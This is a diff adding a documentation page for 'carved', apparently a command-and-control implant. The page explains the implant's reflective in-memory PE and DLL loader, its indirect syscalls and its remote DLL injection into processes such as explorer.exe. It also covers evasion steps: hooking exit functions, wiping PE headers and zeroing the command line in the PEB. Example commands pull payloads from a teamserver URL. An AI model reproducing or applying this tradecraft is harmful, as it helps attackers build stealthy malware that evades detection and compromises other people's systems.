@@ -1,0 +1,123 @@
+---
+title: "Reflective PE and DLL loading"
+description: "carved's in-memory PE and DLL loader: section mapping, relocation processing, import resolution, TLS callbacks, and remote process injection."
+---
+
+carved includes a reflective loader for both PE executables and DLLs, capable of loading them entirely in memory without touching disk. The loader handles the full Windows PE loading process including relocations, imports, and TLS callbacks. All memory operations use NT APIs via indirect syscalls.
+
+## Commands
+
+```text
+load_dll <url>           # load DLL into the current process
+load_pe  <url>           # load PE into the current process
+inject_dll <pid> <url>   # inject DLL into a remote process by PID
+inject_dll <name> <url>  # inject DLL into a remote process by name
+```
+
+`<url>` can be an `http://` or `https://` URL. When no URL is provided, the server sends the binary in `task.Data` and the loader uses that directly.
+
+## Local DLL loading (`load_dll`)
+
+Implemented in `implant/pkg/modules/loader/pe-loader.go` — `LoadDLL`.
+
+<Steps>
+  <Step title="Validate and allocate">
+    Verifies the MZ signature, reads `SizeOfImage` and `SizeOfHeaders` from the optional header, then allocates a contiguous region via `NtAllocateVirtualMemory` and copies the PE headers into it.
+  </Step>
+  <Step title="Section mapping">
+    Iterates over all section headers. For each section with non-zero raw data, copies `SizeOfRawData` bytes from the file offset (`PointerToRawData`) to `baseAddr + VirtualAddress`.
+  </Step>
+  <Step title="Base relocation processing">
+    Calculates `delta = loadedBase - preferredBase`. Walks the base relocation directory and applies two relocation types:
+    - **Type 10** (`IMAGE_REL_BASED_DIR64`): 64-bit absolute pointer fixup.
+    - **Type 3** (`IMAGE_REL_BASED_HIGHLOW`): 32-bit absolute pointer fixup.
+  </Step>
+  <Step title="Import resolution with api-set schema support">
+    Walks the import directory. For each imported DLL, resolves api-set names (`api-ms-win-*`, `ext-ms-*`) to their host DLLs before loading:
+
+    | Api-set prefix | Resolved to |
+    |---|---|
+    | `api-ms-win-crt-*` | `ucrtbase.dll` |
+    | `api-ms-win-core-*` | `kernelbase.dll` |
+    | `ext-ms-*` | `kernelbase.dll` |
+    | `api-ms-win-security-*`, `api-ms-win-eventing-*` | `advapi32.dll` |
+
+    Functions are resolved by name hash or ordinal via `GetFunctionAddress`.
+  </Step>
+  <Step title="TLS callback execution">
+    Locates the TLS directory (data directory index 9). For each non-null callback VA in the callback array, calls it with `(baseAddr, DLL_PROCESS_ATTACH, 0)`.
+  </Step>
+  <Step title="Memory protection per section">
+    Sets final section protections via `NtProtectVirtualMemory` according to section characteristics:
+    - Execute + Write → `PAGE_EXECUTE_READWRITE`
+    - Execute only → `PAGE_EXECUTE_READ`
+    - Write only → `PAGE_READWRITE`
+    - Read only → `PAGE_READONLY`
+  </Step>
+  <Step title="DllMain invocation via shellcode stub">
+    Calls the DLL entry point (`DllMain`) with `(hModule, DLL_PROCESS_ATTACH, 0)` directly via `wc.CallG0`.
+  </Step>
+</Steps>
+
+## Local PE loading (`load_pe`)
+
+Implemented in `implant/pkg/modules/loader/pe-loader.go` — `LoadPe`.
+
+`LoadPe` performs all of the same steps as `LoadDLL` (section mapping, relocations, import resolution, TLS callbacks, memory protection) with the following additional behaviours:
+
+<Steps>
+  <Step title="Exit function hooking">
+    During import resolution, the loader intercepts the following symbols and redirects them to `ExitThread` or `RtlExitUserThread` to prevent the loaded PE from terminating the implant process:
+
+    | Hooked symbol | Redirected to |
+    |---|---|
+    | `ExitProcess`, `exit`, `_exit`, `_Exit` | `ExitThread` |
+    | `RtlExitUserProcess`, `NtTerminateProcess`, `ZwTerminateProcess` | `RtlExitUserThread` |
+  </Step>
+  <Step title="PE header wipe">
+    After TLS callbacks and before launching the entry point, zeros out the first `SizeOfHeaders` bytes at the loaded base address to erase the MZ/PE headers from memory.
+  </Step>
+  <Step title="Command line clearing">
+    Obtains the PEB via `RtlGetCurrentPeb`, then zeroes the `CommandLine` `UNICODE_STRING` buffer in `ProcessParameters` (offset `0x70`) and sets `Length` to 0.
+  </Step>
+  <Step title="Entry point execution">
+    Calls the PE entry point via `RtlCreateUserThread`, creating a new thread in the current process. The thread handle is closed after creation.
+  </Step>
+</Steps>
+
+## Remote DLL injection (`inject_dll`)
+
+Implemented in `implant/pkg/modules/loader/loader.go` — `LoadDLLRemote`.
+
+The remote loader is called by `handleInjectDLL` in `handlers.go`. You can target a process by PID or by name:
+
+```text
+inject_dll 1234 http://teamserver:9000/payloads/my.dll
+inject_dll explorer.exe http://teamserver:9000/payloads/my.dll
+```
+
+When a name is given, the handler resolves it to a PID via `CreateToolhelp32Snapshot` + `Process32FirstW`/`Process32NextW`, then opens the process with `NtOpenProcess`.
+
+<Steps>
+  <Step title="Open the target process">
+    `NtOpenProcess` with full access rights (`0x001F0FFF`).
+  </Step>
+  <Step title="Allocate remote memory">
+    `NtAllocateVirtualMemory` in the target process — `PAGE_READWRITE`, sized to `SizeOfImage`.
+  </Step>
+  <Step title="Write PE into remote memory">
+    `NtWriteVirtualMemory` — writes the PE headers, then each section independently.
+  </Step>
+  <Step title="Apply relocations remotely">
+    If `delta != 0`, reads each relocation patch location from the remote process via `NtReadVirtualMemory`, applies the fixup, and writes it back with `NtWriteVirtualMemory`. Supports type 10 (64-bit) and type 3 (32-bit) relocations.
+  </Step>
+  <Step title="Resolve imports with remote module awareness">
+    For each imported DLL, resolves api-set names, loads the DLL locally to resolve function offsets, then looks up or injects the DLL into the remote process before writing IAT entries remotely via `NtWriteVirtualMemory`.
+  </Step>
+  <Step title="Set remote section protections">
+    `NtProtectVirtualMemory` on each section in the remote process.
+  </Step>
+  <Step title="Invoke DllMain via shellcode stub">
+    Allocates a small `RWX` shellcode stub in the remote process that sets up the three `DllMain` arguments and calls the entry point, then creates a remote thread via `CreateRemoteThread` to execute the stub. Waits up to 10 seconds for completion, then frees the stub.
+  </Step>
+</Steps>
